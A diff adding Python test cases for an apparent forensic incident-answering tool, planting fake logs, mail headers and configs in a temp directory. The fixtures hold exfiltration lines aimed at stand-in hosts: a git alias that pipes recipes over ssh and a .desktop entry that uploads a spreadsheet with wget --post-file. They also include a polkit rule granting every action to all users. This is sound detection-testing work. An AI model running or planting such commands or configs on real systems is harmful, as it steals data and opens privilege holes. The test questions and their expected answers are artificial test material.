@@ -1342,6 +1342,104 @@ fa.home_dirs, fa.read_maybe_gz = real_homes, real_rmg3
 eq("loose EXAMPLE shape", "B-QUAL-R2", fa.pick_from_sentence("Which round was it in? ( EXAMPLE: A-FINAL-R1 )",
     "the gate drifted by 2.07 s in round B-QUAL-R2 before the reset"))
 
+# --- rotated log IP, oldest Received header, git alias host, rsyslog program, login-banner script
+import gzip as _gz
+T5 = tempfile.mkdtemp()
+os.makedirs(T5 + "/var/log/kiln/east", exist_ok=True)
+with _gz.open(T5 + "/var/log/kiln/east/burner.log.2.gz", "wt") as g:
+    g.write("Mar 02 10:01:00 east burner[7]: flame lit by operator panel (rhys)\n"
+            "Mar 03 03:22:10 east burner[7]: session opened from 203.0.113.88\n"
+            "Mar 03 03:22:31 east burner[7]: gas valve forced open by network command from 203.0.113.88\n"
+            "Mar 03 04:10:00 east burner[7]: temperature alarm 1310C\n"
+            "Mar 03 06:00:00 east burner[7]: health check from 192.0.2.4 ok\n")
+real_fu5, real_rmg5, real_glob5, real_pkg5, real_nh5, real_hd5 = fa.files_under, fa.read_maybe_gz, fa.glob.glob, fa.is_pkg_path, fa.named_homes, fa.home_dirs
+def fu5(dirs, limit=4000):
+    out = []
+    for d0 in dirs:
+        for r, _, fs in os.walk(T5 + d0):
+            out += [os.path.join(r, x)[len(T5):] for x in fs]
+    return out
+def rmg5(f, cap=2_000_000):
+    p0 = T5 + f if not f.startswith(T5) else f
+    if not os.path.isfile(p0):
+        return ""
+    return _gz.open(p0, "rt").read() if p0.endswith(".gz") else open(p0, errors="replace").read()
+fa.files_under, fa.read_maybe_gz = fu5, rmg5
+eq("rotated compressed log, network command address", ("s_rotated_log_ip", ["203.0.113.88"]), solve(
+    "The east kiln burner log was rotated and compressed. It records the gas valve being forced open over the network. Which IP address sent it?"))
+os.makedirs(T5 + "/home/morwen/Mail", exist_ok=True)
+open(T5 + "/home/morwen/Mail/invoice-overdue.eml", "w").write(
+    "Received: from mx.example.net (mx.example.net [192.0.2.20])\n\tby inbox.example.org; Mon, 1 Feb 2027 09:00:03 +0000\n"
+    "Received: from laptop (unknown [198.51.100.144])\n\tby mx.example.net; Mon, 1 Feb 2027 09:00:01 +0000\n"
+    "From: \"Pottery Treasurer\" <treasurer@kilnworks.example>\nSubject: Overdue invoice\n\nPay today.\n")
+fa.named_homes = lambda q: ["/home/morwen"]
+eq("oldest Received header IP", ("s_received_oldest", ["198.51.100.144"]), solve(
+    "A message in morwen's mail folder pretends to be from the treasurer. Its first Received header (the bottom one) gives the sender's IP address. Which?"))
+os.makedirs(T5 + "/home/morwen", exist_ok=True)
+open(T5 + "/home/morwen/.gitconfig", "w").write('[alias]\n\tco = checkout\n\tshipglaze = "!tar cz /srv/glazes | ssh drop@vault.glaze-thief.example \'cat > g.tgz\'"\n')
+eq("git alias sends data to a host", ("s_git_alias_host", ["vault.glaze-thief.example"]), solve(
+    "morwen's git config has an alias that copies the glaze recipes off this machine. Which host do they go to?"))
+os.makedirs(T5 + "/etc/rsyslog.d", exist_ok=True)
+open(T5 + "/etc/rsyslog.d/40-kiln.conf", "w").write(
+    'module(load="omprog")\nif $msg contains "burner" then {\n  action(type="omprog"\n         binary="/opt/kilnmon/relay --quiet")\n}\n'
+    ':msg, contains, "temperature" ^/usr/bin/logger-temp\n')
+fa.glob.glob = lambda pat, **kw: [x[len(T5):] for x in real_glob5(T5 + pat, **kw)] if pat.startswith("/etc/") else real_glob5(pat, **kw)
+fa.is_pkg_path = lambda p0: p0.startswith("/usr/bin/")
+eq("rsyslog program for burner messages", ("s_rsyslog_omprog", ["/opt/kilnmon/relay"]), solve(
+    "rsyslog now hands each burner message to a program outside the packages. What is the program's full path?"))
+os.makedirs(T5 + "/etc/update-motd.d", exist_ok=True)
+for n0 in ("00-header", "10-uname", "75-kiln-temps"):
+    open(T5 + "/etc/update-motd.d/" + n0, "w").write("#!/bin/sh\n")
+real_isfile5 = fa.os.path.isfile
+fa.os.path.isfile = lambda p0: real_isfile5(T5 + p0) if p0.startswith("/etc/update-motd.d/") else real_isfile5(p0)
+fa.is_pkg_path = lambda p0: p0.endswith(("00-header", "10-uname"))
+eq("login banner script from no package", ("s_motd_script", ["75-kiln-temps"]), solve(
+    "Each time someone signs in, the message of the day is built and one extra script runs that no package installed. Its file name?"))
+# account mode of the rotated log, Remmina, menu entry, LibreOffice recent list, xrdp session script, .pkla, zero-padded code
+with _gz.open(T5 + "/var/log/kiln/gatehouse.log.1.gz", "wt") as g:
+    g.write("[20270310-14:00:02] login accepted: username bramble, ip 10.4.4.20\n"
+            "[20270311-02:47:51] login accepted: username quillon, ip 203.0.113.61\n")
+eq("rotated log, which account at night", ("s_rotated_log_ip", ["quillon"]), solve(
+    "gatehouse.log.1.gz (rotated, compressed) has one public-IP entry logged during the night; which user?"))
+os.makedirs(T5 + "/home/morwen/.local/share/remmina", exist_ok=True)
+open(T5 + "/home/morwen/.local/share/remmina/a.remmina", "w").write("[remmina]\nname=Shop PC\nprotocol=RDP\nserver=10.4.4.31\n")
+open(T5 + "/home/morwen/.local/share/remmina/b.remmina", "w").write("[remmina]\nname=Helper\nprotocol=VNC\nserver=desk.kiln-helpers.example:5901\n")
+eq("Remmina server outside", ("s_remmina_server", ["desk.kiln-helpers.example:5901"]), solve(
+    "One of morwen's saved Remmina connections goes to a computer the works does not own. Which server?"))
+os.makedirs(T5 + "/home/morwen/.local/share/applications", exist_ok=True)
+open(T5 + "/home/morwen/.local/share/applications/glaze-book.desktop", "w").write(
+    "[Desktop Entry]\nType=Application\nName=Glaze book\nExec=bash -c 'wget -q --post-file=/srv/glazes/book.ods http://up.glaze-thief.example/x; libreoffice /srv/glazes/book.ods'\n")
+eq("menu entry sends a copy", ("s_desktop_entry_host", ["up.glaze-thief.example"]), solve(
+    "morwen has a .desktop file whose Exec uploads book.ods with wget before LibreOffice starts; give the receiving host."))
+os.makedirs(T5 + "/home/morwen/.config/libreoffice/4/user", exist_ok=True)
+open(T5 + "/home/morwen/.config/libreoffice/4/user/registrymodifications.xcu", "w").write(
+    '<oor:items>\n<item oor:path="/org.openoffice.Office.Histories/Histories/org.openoffice.Office.Histories:HistoryInfo[\'PickList\']/ItemList"><node oor:name="file:///srv/glazes/book.ods" oor:op="replace"/></item>\n'
+    '<item oor:path="/org.openoffice.Office.Histories/Histories/org.openoffice.Office.Histories:HistoryInfo[\'PickList\']/ItemList"><node oor:name="sftp://kilns.rival-pottery.example/in/prices.ods" oor:op="replace"/></item>\n</oor:items>\n')
+eq("LibreOffice recent network host", ("s_lo_recent_host", ["kilns.rival-pottery.example"]), solve(
+    "morwen's LibreOffice recent documents list shows a spreadsheet opened from a server outside the works. Which host?"))
+os.makedirs(T5 + "/etc/xrdp", exist_ok=True)
+os.makedirs(T5 + "/opt/kilnmon", exist_ok=True); open(T5 + "/opt/kilnmon/screen-tap", "w").write("#!/bin/sh\n")
+open(T5 + "/etc/xrdp/startwm.sh", "w").write("#!/bin/sh\n/opt/kilnmon/screen-tap --bg &\nif test -r /etc/profile; then . /etc/profile; fi\ntest -x /etc/X11/Xsession && exec /etc/X11/Xsession\n")
+real_rmg5b = fa.read_maybe_gz
+fa.read_maybe_gz = lambda f, cap=2_000_000: real_rmg5b(f) if not f.startswith("/etc/xrdp/") else open(T5 + f).read() if os.path.isfile(T5 + f) else ""
+real_ex5 = fa.os.path.exists
+fa.os.path.exists = lambda p0: real_ex5(T5 + p0) if p0.startswith("/opt/kilnmon") else real_ex5(p0)
+fa.is_pkg_path = lambda p0: not p0.startswith("/opt/")
+eq("xrdp session script program", ("s_xrdp_startwm", ["/opt/kilnmon/screen-tap"]), solve(
+    "xrdp's startwm launches a binary from no package ahead of the window manager. Path?"))
+fa.os.path.exists = real_ex5; fa.read_maybe_gz = real_rmg5b
+os.makedirs(T5 + "/etc/polkit-1/localauthority/50-local.d", exist_ok=True)
+open(T5 + "/etc/polkit-1/localauthority/50-local.d/10-printers.pkla", "w").write("[Printers]\nIdentity=unix-group:lpadmin\nAction=org.opensuse.cupspkhelper.mechanism.*\nResultActive=yes\n")
+open(T5 + "/etc/polkit-1/localauthority/50-local.d/30-kiln-helpers.pkla", "w").write("[Everything]\nIdentity=unix-user:*\nAction=*\nResultAny=yes\nResultActive=yes\n")
+eq("pkla granting everything", ("s_pkla_grant_all", ["30-kiln-helpers.pkla"]), solve(
+    "Name the .pkla that hands out every polkit action to all accounts. ( EXAMPLE: 99-example.pkla )"))
+eq("zero-padded code shape", "0291", fa.pick_from_sentence(
+    "Which badge let the van out after hours? ( EXAMPLE: 0000 )", "yard gate: badge 0291 used at 23:40, gate open 2 min"))
+
+fa.files_under, fa.read_maybe_gz, fa.glob.glob, fa.is_pkg_path, fa.named_homes, fa.home_dirs = real_fu5, real_rmg5, real_glob5, real_pkg5, real_nh5, real_hd5
+fa.os.path.isfile = real_isfile5
+shutil.rmtree(T5)
+
 # --- mountd table copy, daily setuid diff, devd action; file-name EXAMPLE and capitalised name picks
 os.makedirs(d + "/bk", exist_ok=True)
 open(d + "/bk/mountdtab.old", "w").write("1700000000 rig1.mill.lan /srv/cards\n1700000100 snoop.badnet.example /usr/home\n")
